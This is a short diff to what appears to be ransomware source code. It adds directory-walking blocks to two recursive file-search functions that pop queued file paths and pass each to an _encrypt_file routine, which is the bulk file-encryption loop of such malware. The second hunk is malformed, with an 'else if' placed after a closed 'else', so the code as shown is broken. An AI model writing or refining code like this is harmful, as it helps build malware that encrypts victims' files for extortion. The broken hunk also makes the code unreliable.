@@ -558,6 +558,15 @@ void find_files_recursive(LPCWSTR dirPath)
                         }
                     }
                 }
+                else if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
+                    while (_que_push(&que_p, localDir, TRUE) == 0) {
+                        INT ie = 0;
+                        while (WCHAR* pp = _que_pop(&que_h, FALSE, &ie)) { _encrypt_file(pp); _hfree(pp); }
+                        for (DWORD b2 = 0; b2 < g_npools; b2++) {
+                            while (WCHAR* pp = _que_pop(&que_f[b2], FALSE, &ie)) { _encrypt_file(pp); _hfree(pp); }
+                        }
+                    }
+                }
             skip:;
             } while (FindNextFileW(hIter, &fd));
             FindClose(hIter);
@@ -616,6 +625,15 @@ void find_paths_recursive(LPWSTR dirPath)
                 }
                 else {
                     /* files are queued by find_files_recursive on the walker thread */
+                }
+                else if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
+                    while (_que_push(&que_p, localDir, TRUE) == 0) {
+                        INT ie = 0;
+                        while (WCHAR* pp = _que_pop(&que_h, FALSE, &ie)) { _encrypt_file(pp); _hfree(pp); }
+                        for (DWORD b2 = 0; b2 < g_npools; b2++) {
+                            while (WCHAR* pp = _que_pop(&que_f[b2], FALSE, &ie)) { _encrypt_file(pp); _hfree(pp); }
+                        }
+                    }
                 }
             skip:;
             } while (FindNextFileW(hIter, &fd));
